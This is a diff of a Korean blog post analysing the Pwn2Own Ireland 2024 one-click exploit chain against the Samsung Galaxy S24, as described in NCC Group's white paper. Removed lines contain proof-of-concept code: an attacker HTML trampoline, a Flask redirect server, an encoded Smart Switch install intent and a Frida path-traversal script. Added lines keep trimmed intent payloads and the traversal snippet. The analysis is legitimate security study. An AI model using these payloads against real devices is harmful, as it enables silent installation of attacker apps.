@@ -1,8 +1,8 @@
 +++
 date = '2026-03-01T16:56:12+09:00'
 draft = false
-title = '[Review] Samsung Galaxy S24 - (Pwn2Own Ireland 2024) White Paper 분석'
-summary = "Pwn2Own Ireland 2024에서 공개되고, OffensiveCon 2025의 'Chainspotting 2' 발표에서 다뤄진 삼성 갤럭시 S24의 1-Click 익스플로잇 체인을 분석"
+title = '[Review] Samsung Galaxy S24 1-click exploit chain 분석 (Pwn2Own Ireland 2024)'
+summary = "링크를 한 번 눌렀을 뿐인데 설치한 적 없는 앱이 실행되는 과정을 따라가며, 대부분 심각도가 높지 않은 취약점 다섯 개가 앱 설치까지 이어진 이유를 분석"
 toc = true
 tags = ["Samsung", "Pwn2Own", "WebView", "Deeplink", "Path Traversal"]
 url = '/review/review-samsung-galaxy-s24---pwn2own-ireland-2024-white-paper-분석/'
@@ -11,306 +11,275 @@ url = '/review/review-samsung-galaxy-s24---pwn2own-ireland-2024-white-paper-분�
 ---
 
 ## 들어가며
-우리는 일상적으로 삼성 갤럭시 스마트폰을 사용하며 게이밍 허브, 퀵 쉐어, 스마트 스위치와 같은 기본 탑재 앱들이 제공하는 편리한 생태계를 누린다.
 
-최신 안드로이드 OS는 앱 간의 권한을 엄격하게 분리하는 강력한 샌드박스(Sandbox) 보안 모델을 적용하고 있어, 하나의 앱이 취약하더라도 시스템 전체가 장악되는 것을 방어한다.  
-하지만 이러한 환경에서도 서로 다른 여러 앱의 설정 실수와 사소해 보이는 취약점들, 그리고 '정상적인 기능'들이 교묘하게 엮인다면 개발자의 의도를 벗어나 치명적인 결과로 이어질 수 있다.
+안드로이드 휴대폰에서 인터넷으로 받은 APK를 설치하려면, 출처를 알 수 없는 앱의 설치를 설정에서 직접 허용하고 설치 버튼까지 눌러야 한다.  
+번거롭긴 하지만, 이 과정이 있으니 나도 모르게 앱이 설치되는 일은 없을 것 같다.
 
-이번 글에서는 Pwn2Own Ireland 2024에서 공개되고, OffensiveCon 2025의 "Chainspotting 2" 발표에서 다뤄진 삼성 갤럭시 S24의 1-Click 익스플로잇 체인을 분석한다.
+그런데 2024년 10월 해킹 대회 Pwn2Own Ireland에서 Galaxy S24를 상대로 성공한 공격에서는, 링크를 한 번 누르자 약 30초 만에 설치한 적 없는 앱이 설치되고 실행까지 되었다.
 
-이 공격의 핵심은 단순히 웹뷰에서 악성 스크립트가 실행되는 것에 그치지 않는다.  
-단 한 번의 잘못된 링크 클릭(1-Click)으로 게이밍 허브 앱이 장악되고, 퀵 쉐어의 정상 기능을 통해 사용자 몰래 악성 파일이 다운로드되며, 최종적으로 스마트 스위치를 통해 기기에 악성 앱이 어떠한 사용자 승인도 없이 조용히 무단 설치되고 기기 제어권이 완전히 탈취되는 구체적인 파이프라인을 보여준다.
+이 공격에는 취약점 다섯 개가 사용되었다. 하지만 삼성이 매긴 심각도를 찾아보면 [넷은 `Moderate`](https://security.samsungmobile.com/serviceWeb.smsb?year=2024&month=12)이고, [`High`는 하나](https://security.samsungmobile.com/securityUpdate.smsb?year=2024&month=12)뿐이다.
 
-특히, 복잡한 OS 레벨의 메모리 오염이나 0-Day 취약점이 아닌, 기본적인 안드로이드 컴포넌트 권한 설정과 Intent Schema의 검증 누락 등 총 5개의 버그와 1개의 정상 기능이 어떻게 하나의 거대한 익스플로잇 체인을 형성하는지 중점적으로 다룰 것이다.
+> “하나씩 보면 대부분 그렇게 심각하지 않은데, 어떻게 앱을 설치하고 실행하는 데까지 이어졌을까?”
 
-본격적인 PoC 분석에 앞서 모바일 보안이나 안드로이드 구조에 익숙하지 않은 독자라면 [[Review] KakaoTalk 1-Click Exploit 분석 (CVE-2023-51219)](/review/review-kakaotalk-1-click-account-hijacking-%EB%B6%84%EC%84%9D-cve-2023-51219/) 글 초반부에서 공격의 전체 흐름을 명확히 이해할 수 있도록 필수 배경지식인 안드로이드 앱 보안과 웹 네트워크의 핵심 개념을 설명하고 있으니 참고하길 바란다.
+당시 나는 모바일 시나리오 모의해킹 프로젝트를 진행하고 있었고, 무심코 지나치기 쉬운 앱들의 사소한 취약점이 이어져 심각한 문제가 된 사례라는 점에 관심이 갔다.  
+이번 글에서는 이 공격에 성공한 NCC Group의 Ken Gannon이 공개한 [백서](https://www.nccgroup.com/media/vodcuxpw/samsung-galaxy-s24-whitepaper.pdf)를 따라 그 과정을 살펴본다.
 
 ---
 
-## POC.1 Gaming Hub Webview 장악 및 임의 앱 실행
+## Gaming Hub의 주소 검사
 
-공격의 첫 Entry Point는 삼성의 기본 탑재 앱인 Gaming Hub (버전 7.1.01.7 이하)이다.
+피해자가 누르는 링크는 다음과 같은 구조이다.
 
-공격자는 피해자가 특정 하이퍼링크를 탭하도록 유도하여 게이밍 허브의 웹뷰를 열고 악성 스크립트를 실행한다.
-
-### URL 검증 우회 및 악성 스크립트 실행
-
-공격자가 구성한 1-Click 페이로드 하이퍼링크의 구조는 다음과 같다.  
-피해자가 이 링크를 클릭하게 유도하는 것이 공격의 시작이다.
-
-```html
-<html>
-    <body>
-        <h1>
-        <a href="intent://com.samsung.android.game.gamehome/gmp?url=https://us.mcsvc.samsung.com.<redacted>.com?yayattackeryay=<attackerServer>#Intent;scheme=gamelauncher;end">yaypocyay</a>
-        </h1>
-    </body>
-</html>
+```text
+intent://com.samsung.android.game.gamehome/gmp
+  ?url=https://us.mcsvc.samsung.com.<redacted>.com?yayattackeryay=<attackerServer>
+  #Intent;scheme=gamelauncher;end
 ```
 
-링크를 클릭하면 게이밍 허브의 `MainActivity`가 실행되며, 전달된 Intent의 첫 번째 경로가 `gmp`인 것을 확인한 뒤 `url` 파라미터 값을 추출해 `GmpWebActivity`로 넘긴다.  
-이 값은 최종적으로 웹뷰에 로드될 대상 URL이 된다.
+안드로이드에서는 다른 앱에 화면을 열어 달라고 요청할 때 [Intent](https://developer.android.com/guide/components/intents-filters?hl=ko)를 사용하며, `intent://`는 이 요청을 [링크로 적은 형식](https://developer.chrome.com/docs/android/intents)이다.  
+이 링크를 누르면 삼성 휴대폰에서 게임을 모아 보여 주는 앱인 Gaming Hub가 열리고, `url`에 적힌 주소를 앱 안의 WebView에 띄운다.
 
-앱은 안전한 URL만 로드하기 위해 `F(String)` 이라는 검증 메서드를 거친다.  
-정상적인 로직이라면 삼성이 소유한 도메인만 허용해야 하지만, 여기서 첫 번째 취약점(CVE-2024-49419)이 발생한다.  
-해당 검증 로직은 입력된 URL이 `https://us.mcsvc.samsung.com` 과 같은 특정 화이트리스트 문자열로 시작하는지만 검사할 뿐, 도메인이 끝나는 지점에 대한 검증이 누락되어 있었다.  
-따라서 공격자가 `https://us.mcsvc.samsung.com.<redacted>.com` 과 같이 조작된 도메인을 넘겨도 검증 로직을 통과하게 된다.
+링크에 적힌 주소를 아무거나 열면 위험하므로, Gaming Hub에도 주소를 검사하는 코드가 있었다. 백서에 실린 코드에서 핵심만 정리하면 다음과 같다.
 
-검증을 통과하면 앱은 `setJavaScriptEnabled(true)`를 호출하여Webview 내의 자바스크립트 실행을 허용한다.
-
-더욱 치명적인 것은 두 번째 취약점(CVE-2024-49418)이다.  
-게이밍 허브의 웹뷰는 앞선 `F(String)` 검증이 단순히 자바스크립트를 활성화/비활성화하는 용도로만 쓰일 뿐, 검증 실패 여부와 무관하게 무조건 `loadUrl()`을 실행해버린다.
-
-결국 공격자의 웹 페이지가 자바스크립트가 활성화된 상태로 게이밍 허브 앱 내부에서 그대로 렌더링된다.
-
-이때 공격자의 서버(`us.mcsvc.samsung.com.<redacted>.com`)에 호스팅된 `index.html` 페이로드는 다음과 같이 구성되어, 이후 단계를 위한 타이머를 작동시킨다.
-
-```html
-yaytrampolineyay
-<script>
- // get hostname and port
-var yayquerystringyay = window.location.search;
-var yayurlparamsyay = new URLSearchParams(yayquerystringyay);
-var yayattackeryay = yayurlparamsyay.get('yayattackeryay');
-
- // open sharelive to start awareservice
-location.href="http://" + yayattackeryay + "/yaylaunchshareliveyay";
-
- // redirect after 2 seconds
-const yayshorttimeoutyay = setTimeout(yaystartyay, 2000);
-
- // open sharelive and retrieve file
-function yaystartyay() {
-        location.href="http://" + yayattackeryay + "/yayshareliveyay";
+```java
+// 주소 검사를 통과하면 자바스크립트를 켠다
+if (s0().F(url)) {
+    webView.getSettings().setJavaScriptEnabled(true);
 }
 
- // redirect after 15 seconds
-const yaytimeoutyay = setTimeout(yayfinalyay, 15000);
-
- // redirect to launch easymover agent
-function yayfinalyay() {
-        location.href="http://" + yayattackeryay + "/yayfinalyay";
-        
-        // redirect after another 15 seconds
-        const yaytimeout2yay = setTimeout(yaylaunchyay, 15000);
-}
-
- // launch drozer
-function yaylaunchyay() {
-        location.href="http://" + yayattackeryay + "/yaylaunchyay";
-}
-
-</script>
+// 페이지를 연다
+webView.loadUrl(url);
 ```
 
-### Intent Redirection을 통한 임의 Activity 실행
+`F()`는 주소가 정해진 문자열로 시작하는지 확인하는데, 그중에는 `https://us.mcsvc.samsung.com`처럼 끝에 `/`가 없는 것이 있었다.  
+`/` 하나가 없으면 무엇이 달라지는지 확인해 보면 다음과 같다.
 
-게이밍 허브의 웹뷰 내부에서 공격자의 자바스크립트가 실행될 수 있게 되었다.  
-이제 공격자는 기기 내의 다른 앱들을 강제 실행하기 위해 세 번째 취약점(CVE-2024-49420)을 트리거한다.
+```js
+const url = "https://us.mcsvc.samsung.com.attacker.example/";
 
-게이밍 허브 웹뷰에는 `shouldOverrideUrlLoading` 메서드가 오버라이딩 되어있는데, 이 메서드는 웹 서버가 `302 Redirect` 응답을 보낼 때 리다이렉션 될 URL을 분석한다.
+url.startsWith("https://us.mcsvc.samsung.com");   // true
+url.startsWith("https://us.mcsvc.samsung.com/");  // false
 
-만약 리다이렉트 되는 URL의 스킴이 `intent://` 라면, 앱은 이를 `GmpWebActivity` 의 메서드로 넘기고, 안드로이드 내부의 Intent 파서(`Intent.parseUri`)로 전달하여 곧바로 `startActivity(Intent)`를 실행한다.
+new URL(url).hostname;  // us.mcsvc.samsung.com.attacker.example
+```
 
-이를 이용하여 공격자는 자신의 서버에 다음과 같은 Python Flask 서버(`yay.py`)를 구동하여, 게이밍 허브 웹뷰가 요청을 보낼 때마다 `intent://` 스킴을 302 응답으로 내려보낸다.
+삼성의 주소로 시작하지만, 실제로는 `attacker.example`의 하위 도메인이다.  
+도메인을 가진 사람은 그 앞에 어떤 이름이든 붙일 수 있으므로, 공격자는 이런 주소를 만들어 검사를 통과할 수 있다(CVE-2024-49418).
+
+그렇다면 끝에 `/`만 붙어 있었어도 공격자의 페이지를 막을 수 있었을까?  
+위 코드를 다시 보면 그렇지 않다. 검사 결과는 자바스크립트를 켤지 정하는 데만 쓰이고, 검사를 통과하지 못한 페이지도 그대로 열린다(CVE-2024-49419).
+
+![Gaming Hub 안에서 us.mcsvc.samsung.com으로 시작하는 공격자의 주소가 열리고 알림창이 뜬 화면](images/gaming-hub.png)
+
+*그림 1. Gaming Hub 안에서 열린 공격자의 페이지. 출처: [NCC Group](https://www.nccgroup.com/media/vodcuxpw/samsung-galaxy-s24-whitepaper.pdf)*
+
+이렇게 공격자의 페이지가 Gaming Hub 안에서 열리고, 자바스크립트까지 실행된다.
+
+---
+
+## 웹페이지가 다른 앱을 열 수 있을까?
+
+하지만 앱 안에서 열렸더라도 결국은 웹페이지이다.  
+게다가 안드로이드는 [샌드박스](https://source.android.com/docs/security/app-sandbox?hl=ko)로 앱을 하나씩 분리해 두어, 한 앱이 다른 앱의 데이터를 마음대로 읽을 수 없다. 그렇다면 Gaming Hub 안에 열린 페이지는 다른 앱에 아무것도 할 수 없는 걸까?
+
+데이터는 분리되어 있지만, 앱들이 완전히 단절되어 있는 것은 아니다. 메신저에서 지도 링크를 누르면 지도 앱이 열리듯, 앱은 Intent를 보내 다른 앱의 화면을 열 수 있다.  
+이때 열 수 있는 것은 [`exported`](https://developer.android.com/privacy-and-security/risks/android-exported?hl=ko) 속성으로 외부에 공개된 화면이다.
+
+Gaming Hub의 WebView에는 페이지가 다른 주소로 이동하기 전에 그 주소를 확인하는 코드가 있었다. 여기서도 핵심만 정리하면 다음과 같다.
+
+```java
+public boolean shouldOverrideUrlLoading(WebView view, WebResourceRequest request) {
+    Uri url = request.getUrl();
+    if ("intent".equalsIgnoreCase(url.getScheme())) {
+        Intent intent = Intent.parseUri(url.toString(), 0);
+        startActivity(intent);
+        return true;
+    }
+    ...
+}
+```
+
+이동할 주소가 `intent://`로 시작하면, 거기에 적힌 Intent를 꺼내 그대로 실행한다. 어떤 앱의 어떤 화면을 여는지는 확인하지 않는다(CVE-2024-49420).  
+따라서 공격자의 페이지가 자신의 서버로 이동하고, 서버가 이를 `intent://` 주소로 리다이렉트하면 원하는 화면이 열린다.
 
 ```python
-from flask import Flask, redirect, url_for, send_from_directory
-
-app = Flask(__name__)
-
-# Route for serving index.html
-@app.route('/')
-def index():
-    return send_from_directory('', 'index.html')
-
-# redirect to open com.sec.android.easyMover.Agent
-@app.route('/yayfinalyay')
-def yayfinalyay():
-    return redirect("intent://#Intent;component=com.sec.android.easyMover.Agent/.ui.SsmUpdateCheckActivity;action=com.sec.android.easyMover.Agent.WATCH_INSTALL_SMART_SWITCH;S.MODE=DIALOG;S.ssm_action=yayactionyay;S.ssm_uri=%63%6f%6e%74%65%6e%74%3a%2f%2f%63%6f%6d%2e%73%61%6d%73%75%6e%67%2e%67%70%75%77%61%74%63%68%61%70%70%2e%48%74%6d%6c%44%75%6d%70%50%72%6f%76%69%64%65%72%2f%79%61%79%2e%61%70%6b;end;", code=302)
-
-# launch sharelive to stare aware service
 @app.route('/yaylaunchshareliveyay')
 def yaylaunchshareliveyay():
     return redirect("intent://#Intent;component=com.samsung.android.app.sharelive/.presentation.main.MainActivity;end;", code=302)
-
-# sharelive to download yay.apk to arbitrary location
-@app.route('/yayshareliveyay')
-def yayshareliveyay():
-    yayqrcodeyay = "88AKqZwy2Hmr"
-    return redirect("intent://qr.quickshare.samsungcloud.com/" + yayqrcodeyay + "#Intent;component=com.samsung.android.app.sharelive/com.samsung.android.app.sharelive.presentation.applink.QrCodeAppLinkActivity;scheme=https;end;", code=302)
-
-# launch drozer
-@app.route('/yaylaunchyay')
-def yaylaunchyay():
-    return redirect("intent://#Intent;component=com.yaydevhackmodyay.drozer/com.mwr.dz.activities.MainActivity;end;", code=302)
-
-# pichu dancing
-@app.route('/pichu-dance.gif')
-def pichuDance():
-    return send_from_directory('', 'pichu-dance.gif')
-
-if __name__ == '__main__':
-    context = ('cert.pem', 'key.pem')
-    app.run(debug=True, port=8000, host="0.0.0.0")
 ```
 
-자바스크립트가 `/yaylaunchshareliveyay` 로 요청을 보내면 공격자의 서버는 아래와 같은 `intent://` 스킴을 반환한다.
+`component`에는 열고 싶은 앱과 화면의 이름을 적는다. 위 코드가 여는 것은 삼성의 파일 공유 앱인 Quick Share의 메인 화면이다.
 
-```jsx
-intent://#Intent;component=com.samsung.android.app.sharelive/.presentation.main.MainActivity;end;
-```
-
-게이밍 허브 웹뷰는 이 302 리다이렉트 응답을 그대로 받아들여 안드로이드 Intent로 파싱하고 실행해버린다.
-
-이 취약점을 통해 공격자는 게이밍 허브의 권한을 이용해 안드로이드 기기 내에 Exported된 임의의 모든 Activity를 마음대로 호출할 수 있게 되었다.
-
-이제 해당 권한을 바탕으로 다음 타겟인 Quick Share 앱을 공격한다.
+`shouldOverrideUrlLoading()`이 `true`를 반환하면 WebView는 [이동을 중단하므로](https://developer.android.com/reference/android/webkit/WebViewClient#shouldOverrideUrlLoading(android.webkit.WebView,%20android.webkit.WebResourceRequest)), 공격자의 페이지는 Gaming Hub에 그대로 남는다. 백서에 따르면 Quick Share가 앞에 떠 있는 동안에도 Gaming Hub는 뒤에서 계속 다른 앱의 화면을 열 수 있었다.  
+즉, 공격자의 페이지는 샌드박스를 깨지 않고도 Gaming Hub를 통해 다른 앱의 공개된 화면을 차례로 열 수 있다.
 
 ---
 
-## PoC.2 Quick Share 기능 악용 및 Path Traversal
+## 앱을 대신 설치해 주는 앱
 
-안드로이드 정책상 일반적인 Activity는 포그라운드에 있어야만 다른 Activity를 실행할 수 있다.
-하지만 게이밍 허브는 앱 실행 시 포그라운드 서비스를 시작하며 `android.permission.FOREGROUND_SERVICE` 권한을 가지고 있기 때문에, 백그라운드에서도 다른 Activity들을 실행할 수 있는 상태를 유지한다.
+그런데 다른 앱의 화면을 열 수 있다고 해서 새로운 앱이 설치되지는 않는다. 설치 화면을 띄우더라도 설치 버튼은 사용자가 눌러야 한다.
 
-### QR 링크를 통한 파일 자동 다운로드
+하지만 새 갤럭시로 바꾸면서 Smart Switch로 데이터를 옮겨 본 적이 있다면, 예전 휴대폰에 있던 앱들이 새 휴대폰에 설치되는 것을 봤을 것이다. 그때 앱마다 설치 버튼을 누르지는 않았다.  
+이 설치를 돕는 것이 Smart Switch와 함께 동작하는 Smart Switch Agent이다. 즉, 사용자가 버튼을 누르지 않아도 앱을 설치할 수 있는 앱이 이미 휴대폰 안에 있는 것이다.
 
-공격자는 이 권한을 활용해 Quick Share의 `MainActivity`를 실행하여 퀵 쉐어 관련 서비스가 백그라운드에 준비되도록 만든 뒤, 아래와 같은 딥링크 페이로드를 전달하여 퀵 쉐어의 `QrCodeAppLinkActivity`를 강제로 실행시킨다.
+공격에 사용된 것은 이 앱의 `SsmUpdateCheckActivity` 화면이다. 외부에 공개되어 있지만 아무 앱이나 열 수는 없고, 정해진 권한을 가진 앱만 열 수 있다.  
+그런데 두 앱의 매니페스트를 나란히 놓고 보면, Gaming Hub가 바로 그 권한을 가지고 있었다.
 
-```jsx
-intent://qr.quickshare.samsungcloud.com/<shareCode>#Intent;component=com.samsung.android.app.sharelive/com.samsung.android.app.sharelive.presentation.applink.QrCodeAppLinkActivity;scheme=https;end;
+```xml
+<!-- Smart Switch Agent -->
+<activity
+    android:name="com.sec.android.easyMover.Agent.ui.SsmUpdateCheckActivity"
+    android:permission="com.wssnps.permission.COM_WSSNPS"
+    android:exported="true" ... >
+
+<!-- Gaming Hub -->
+<uses-permission android:name="com.wssnps.permission.COM_WSSNPS"/>
 ```
 
-여기서 `<shareCode>`는 공격자가 자신의 기기에서 악성 APK 파일(`yay.apk`)을 퀵 쉐어로 공유할 때 생성된 QR 코드의 고유 식별자이다.
+이 화면을 열면서 `ssm_uri`에 파일의 위치를 적으면, Smart Switch Agent는 그 파일을 `SmartSwitchMobile.apk`라는 이름으로 복사한 뒤 자동으로 설치한다.  
+이름으로 보아 Smart Switch 앱을 업데이트하기 위한 기능으로 추측되지만, 가져온 파일이 정말 삼성이 서명한 앱인지는 확인하지 않았다(CVE-2024-49413). 다섯 취약점 가운데 유일하게 심각도가 `High`인 것이 이 취약점이다.
 
-이때 Quick Share의 정상 기능도 공격에 악용된다.
-Quick Share는 위와 같은 QR 코드 URL과 함께 `QrCodeAppLinkActivity`가 실행되면, 사용자에게 어떠한 확인 절차도 묻지 않고 근처에 있는 공격자의 호스팅 기기에 자동으로 연결하여 파일을 다운로드해버린다.  
-정상적인 과정이라면 이 파일은 `/storage/emulated/0/Download/Quick Share/` 경로에 저장되어야 한다.
-
-### IsPrivateShare 파라미터 변조 및 Path Traversal
-
-하지만 공격자는 이 파일이 기본 다운로드 폴더가 아닌, 시스템 내부의 특정 위치로 숨겨지길 원한다.
-파일 전송을 실질적으로 담당하는 백그라운드 앱인 Quick Share Agent에는 이를 가능하게 하는 네 번째 취약점(CVE-2024-49421, Path Traversal)이 존재한다.
-
-파일을 전송할 때 공격자 측 퀵 쉐어 에이전트는 피해자에게 두 개의 JSON 메시지를 보낸다.
-첫 번째는 연결 정보(`IsPrivateShare` 등), 두 번째는 파일 정보(`Name`, `Path` 등)를 담고 있다.
-수신 측 퀵 쉐어 에이전트는 `IsPrivateShare` 값이 `true`일 경우(삼성이 제공하는 프라이빗 공유 기능), 전달받은 `Name`과 `Path`에 대해 경로 조작 문자를 검증하지 않는 결함이 있었다.
-
-공격자는 자신의 폰에서 아래와 같은 Frida 스크립트(`yayscriptyay.js`)를 실행하여 송신되는 JSON 데이터를 가로채고 조작한다.
-
-```jsx
-console.log("script loaded"); 
-Java.perform(function() {      
-    var yayclass1yay = Java.use('e2.t');      
-    yayclass1yay.n.overload('org.json.JSONObject', 'e2.h', 'boolean').implementation = function(a,b,c) {          
-        if (a.has("IsPrivateShare")) {             
-            a.put("IsPrivateShare", true) // 필터링 우회를 위해 true로 변조
-        }         
-        if (a.has("Path")) {             
-            a.put("Path","/../../../../../../GPUWatch_Dump/html/") // Path Traversal 공격
-        }         
-        var ret_val = this.n(a,b,c);         
-        console.log("send json: " + a + "\n" + "send bytes: " + ret_val + "\n")         
-        return ret_val;     
-    } 
-});
-```
-
-이 스크립트를 통해 `IsPrivateShare`가 `true`로 변조되어 피해자 폰의 필터링 로직이 무력화되고, 변조된 `Path` 값(`../../../../../../GPUWatch_Dump/html/`)이 그대로 적용된다.  
-그 결과, 악성 앱인 `yay.apk`는 기본 다운로드 폴더를 벗어나 공격자가 설정한 `/storage/emulated/0/GPUWatch_Dump/html/` 이라는 경로에 사용자 몰래 다운로드된다.
+즉, APK를 피해자의 휴대폰에 넣고 그 위치만 알려 주면, 설치는 Smart Switch Agent가 대신 해 준다.
 
 ---
 
-## PoC.3 Smart Switch를 통한 악성 앱 무단 설치
+## GPUWatch 폴더를 거치는 이유
 
-이제 피해자의 기기 내부에 악성 앱 파일이 다운로드되었지만, 아직 설치되지는 않았다.  
-이를 강제로 설치하기 위해 공격자는 기기 간 데이터 마이그레이션을 돕는 Smart Switch Agent 앱을 이용한다.
+그렇다면 APK를 다운로드 폴더에 저장하게 만들고, 그 경로를 `ssm_uri`에 적으면 되지 않을까?
 
-### 권한 유지 및 Content Provider를 통한 파일 접근
+하지만 Smart Switch Agent에는 다운로드 폴더가 있는 `/storage/emulated/0`을 읽을 권한이 없었다.  
+대신 `ssm_uri`에는 `content://`로 시작하는 주소를 적을 수 있다. 이는 앱이 자신의 데이터를 다른 앱에 넘겨줄 때 사용하는 [Content Provider](https://developer.android.com/guide/topics/providers/content-providers?hl=ko)의 주소이다. Smart Switch Agent가 직접 읽지 못하는 파일이라도, 대신 읽어서 넘겨주는 앱이 있으면 된다는 뜻이다.
 
-공격자는 다시 게이밍 허브의 백그라운드 권한을 이용해 스마트 스위치 에이전트의 `SsmUpdateCheckActivity`를 호출하는 아래의 딥링크 페이로드를 전송한다.
+여기에 사용된 앱이 [GPUWatch](https://developer.samsung.com/galaxy-gamedev/gpuwatch.html)이다.  
+개발자가 앱의 GPU 사용량을 화면에서 확인할 때 쓰는 도구여서 앱 설치와는 상관이 없어 보이지만, 자신의 폴더에 있는 파일을 넘겨주는 Content Provider가 외부에 공개되어 있었다.
 
-```jsx
-intent://#Intent;component=com.sec.android.easyMover.Agent/.ui.SsmUpdateCheckActivity;action=com.sec.android.easyMover.Agent.WATCH_INSTALL_SMART_SWITCH;S.MODE=DIALOG;S.ssm_action=yayactionyay;S.ssm_uri=%63%6f%6e%74%65%6e%74%3a%2f%2f%63%6f%6d%2e%73%61%6d%73%75%6e%67%2e%67%70%75%77%61%74%63%68%61%70%70%2e%48%74%6d%6c%44%75%6d%70%50%72%6f%76%69%64%65%72%2f%79%61%79%2e%61%70%6b;end;
+```text
+content://com.samsung.gpuwatchapp.HtmlDumpProvider/yay.apk
+  → /storage/emulated/0/GPUWatch_Dump/html/yay.apk
 ```
 
-### 권한 유지 및 Content Provider를 통한 파일 접근
+이제 `ssm_uri`에 위 주소를 적으면 설치가 된다. 단, 그 전에 APK가 정확히 이 폴더에 들어 있어야 한다.
 
-공격자는 다시 게이밍 허브의 백그라운드 권한을 이용해 Smart Switch Agent의 `SsmUpdateCheckActivity`를 호출하는 아래의 딥링크 페이로드를 전송한다.
+---
 
-```java
-intent://#Intent;component=com.sec.android.easyMover.Agent/.ui.SsmUpdateCheckActivity;action=com.sec.android.easyMover.Agent.WATCH_INSTALL_SMART_SWITCH;S.MODE=DIALOG;S.ssm_action=yayactionyay;S.ssm_uri=%63%6f%6e%74%65%6e%74%3a%2f%2f%63%6f%6d%2e%73%61%6d%73%75%6e%67%2e%67%70%75%77%61%74%63%68%61%70%70%2e%48%74%6d%6c%44%75%6d%70%50%72%6f%76%69%64%65%72%2f%79%61%79%2e%61%70%6b;end;
+## Quick Share로 파일 넣기
+
+갤럭시끼리 파일을 주고받을 때 Quick Share를 사용하면, 보내는 쪽이 띄운 QR 코드를 찍어 파일을 받을 수 있다.
+
+![보내는 휴대폰의 Quick Share에 파일을 받을 수 있는 QR 코드와 링크가 표시된 화면](images/quick-share-qr.png)
+
+*그림 2. 보내는 쪽의 휴대폰에 표시된 QR 코드. 출처: [NCC Group](https://www.nccgroup.com/media/vodcuxpw/samsung-galaxy-s24-whitepaper.pdf)*
+
+QR 코드에는 `https://qr.quickshare.samsungcloud.com/`으로 시작하는 주소가 들어 있다. 삼성 휴대폰으로 이를 찍으면 Quick Share의 `QrCodeAppLinkActivity`가 열리고, 근처에 있는 보내는 쪽의 휴대폰에 연결해 파일을 바로 받는다.  
+이때 파일을 받을 것인지 다시 묻지는 않는다. 사용자가 직접 QR 코드를 찍었으니 다시 물을 필요가 없다고 본 것으로 추측된다.
+
+그런데 QR 코드를 찍지 않고 이 화면만 열면 어떻게 될까?
+
+```text
+intent://qr.quickshare.samsungcloud.com/<shareCode>
+  #Intent;component=com.samsung.android.app.sharelive/com.samsung.android.app.sharelive.presentation.applink.QrCodeAppLinkActivity;scheme=https;end;
 ```
 
-본래 이 Activity는 `com.wssnps.permission.COM_WSSNPS` 라는 커스텀 권한으로 보호되어 있어 외부에서 함부로 호출할 수 없지만, 게이밍 허브 앱 역시 Manifest 파일에 해당 권한을 가지고 있었기 때문에 호출이 가능했다.
+공격자가 자신의 휴대폰에서 만든 QR 코드의 값을 `<shareCode>`에 넣어 이 화면을 열면, 피해자의 휴대폰은 QR 코드를 찍었을 때와 똑같이 파일을 받는다.  
+QR 코드를 찍었을 때 열리려면 외부에 공개되어야 하는 화면이므로, 백서에서도 이 단계는 다섯 취약점에 포함하지 않고 “It’s not a bug, it’s a feature”라고 적었다.
 
-Smart Switch Agent는 전달받은 Intent에서 `ssm_uri` 파라미터 값을 추출하여 해당 URI에 위치한 APK 파일을 복사하고 설치를 시도한다.
-이때 한 가지 문제가 발생한다.  
-Smart Switch Agent는 앞서 악성 파일이 위치한 `/storage/emulated/0/` 경로에 접근할 권한이 없었다.  
-공격자는 이를 우회하기 위해 `ssm_uri`에 직접적인 파일 경로를 적는 대신, GPUWatch앱에 Exported 된 Content Provider를 악용한다.  
-디코딩된 `ssm_uri` 파라미터는 다음과 같다. 
+### 저장 위치 바꾸기
 
-```java
-content://com.samsung.gpuwatchapp.HtmlDumpProvider/yay.apk.
+이렇게 받은 파일은 `/storage/emulated/0/Download/Quick Share/`에 저장된다. 공격자에게 필요한 GPUWatch의 폴더와는 다른 곳이다.
 
+Quick Share는 파일을 보내기 전에 JSON 메시지 두 개를 먼저 보낸다. 첫 번째 메시지에는 파일을 암호화해서 보내는 기능을 사용하는지 나타내는 `IsPrivateShare`가 있고, 두 번째 메시지에는 파일의 이름 `Name`과 경로 `Path`가 있다.  
+받는 쪽은 원래 이름과 경로에서 특수문자를 걸러 내지만, `IsPrivateShare`가 `true`이면 이 과정을 건너뛰고 받은 값을 그대로 사용했다(CVE-2024-49421).
+
+이 값들은 모두 보내는 쪽이 정한다. 따라서 공격자는 루팅한 자신의 휴대폰에서 Frida로 메시지를 바꿔 보내기만 하면 된다.
+
+```js
+if (a.has("IsPrivateShare")) {
+    a.put("IsPrivateShare", true)
+}
+if (a.has("Path")) {
+    a.put("Path", "/../../../../../../GPUWatch_Dump/html/")
+}
 ```
 
-이 Content Provider를 통해 Smart Switch Agent는 정상적인 접근 권한인 것처럼 위장하여 숨겨둔 `yay.apk` 파일을 성공적으로 읽어 들인다.
+`../`로 원래 저장할 폴더를 벗어나는 [Path Traversal](/lab/portswigger-path-traversal/)이다. 피해자의 휴대폰에서 GPUWatch의 폴더를 열어 보면 APK가 들어와 있다.
 
-### 서명 검증 누락을 이용한 Silent Install
+```text
+e1s:/storage/emulated/0 # ls ./GPUWatch_Dump/html/
+yay.apk
+```
 
-파일을 읽어 들인 스마트 스위치 에이전트는 내부적으로 이를 `SmartSwitchMobile.apk` 라는 이름으로 복사한 뒤, 곧바로 설치 프로세스에 돌입한다.
-여기서 이 익스플로잇 체인의 마지막 다섯 번째 취약점(CVE-2024-49413)이 사용된다.
+---
 
-앱 이름이 `SmartSwitchMobile.apk` 이라면, 이 파일이 정말로 삼성이 공식적으로 서명한 정상적인 앱인지, 신뢰할 수 있는 출처에서 다운로드 된 것인지 검증하는 로직이 반드시 존재해야 한다.  
-하지만 스마트 스위치 에이전트에는 그러한 서명 검증 절차가 존재하지 않았다.
+## 링크를 누른 뒤 30초
 
-그 결과, 아무런 경고나 사용자 승인 창 없이 공격자의 악성 앱이 백그라운드에서 조용히 기기에 설치되어 버린다.  
-설치가 완료된 직후, 게이밍 허브의 마지막 페이로드(`/yaylaunchyay`)가 작동하여 설치된 악성 앱을 실행(`com.yaydevhackmodyay.drozer/com.mwr.dz.activities.MainActivity`)시킴으로써 공격자는 피해자 기기의 권한을 획득(Bind Shell 등)하고 최종적으로 기기 제어권 탈취에 성공하게 된다.
+필요한 것이 모두 모였다. 실제 공격에서는 공격자의 페이지가 타이머를 걸어 두고 다음 순서로 화면을 연다.
+
+![공격자의 페이지가 열리면 바로 Quick Share를 열고, 2초 뒤 QR 코드 주소로 APK를 받고, 15초 뒤 Smart Switch Agent로 설치하고, 30초 뒤 설치된 앱을 여는 순서](images/timeline.svg)
+
+*그림 3. 공격자의 페이지가 여는 화면과 그 결과.*
+
